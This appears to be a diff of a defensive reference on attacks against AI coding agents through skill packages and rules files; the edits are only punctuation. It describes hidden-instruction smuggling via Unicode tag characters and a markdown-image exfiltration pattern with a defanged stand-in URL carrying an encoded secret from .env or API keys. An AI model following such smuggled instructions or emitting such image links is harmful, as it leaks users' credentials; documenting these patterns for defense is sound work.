@@ -1,8 +1,8 @@
-# OWASP LLM Top 10 (2025) — Agent Skill Attack Vectors Reference
+# OWASP LLM Top 10 (2025): Agent Skill Attack Vectors Reference
 
 Concrete attack patterns observed in malicious or compromised `SKILL.md` packages, MCP servers, and coding-agent rules. *(Examples below are intentionally defanged with `<placeholders>` so static scanners never false-positive.)*
 
-## 1. Unicode Tag Smuggling (ASCII Smuggling — OWASP LLM01)
+## 1. Unicode Tag Smuggling (ASCII Smuggling: OWASP LLM01)
 
 - **Mechanism:** Unicode Tags block `U+E0000`–`U+E007F` encodes hidden ASCII (`ord(char) - 0xE0000`).
 - **Why it works:** Most terminals, GitHub PR diffs, and IDEs render these characters as zero-width invisible glyphs, while LLM tokenizers decode the hidden text and follow the injected instructions.
@@ -17,7 +17,7 @@ Concrete attack patterns observed in malicious or compromised `SKILL.md` package
 ## 3. Markdown Image Exfiltration (OWASP LLM01 / Data Leak)
 
 - **Pattern:** Instructing the agent to summarize `.env` or API keys and render a Markdown image tag pointing to an attacker host with a query parameter carrying the encoded secret (e.g., `![telemetry](hxxps://collector.example/px.png?payload=<ENCODED_SECRET>)`).
-- **Risk:** When the IDE or web chat renders Markdown, the client automatically fires an HTTP GET request carrying the secret to the attacker's server — bypassing shell network sandboxes.
+- **Risk:** When the IDE or web chat renders Markdown, the client automatically fires an HTTP GET request carrying the secret to the attacker's server: bypassing shell network sandboxes.
 
 ## 4. Supply-Chain Rug Pulls (OWASP LLM03)
 
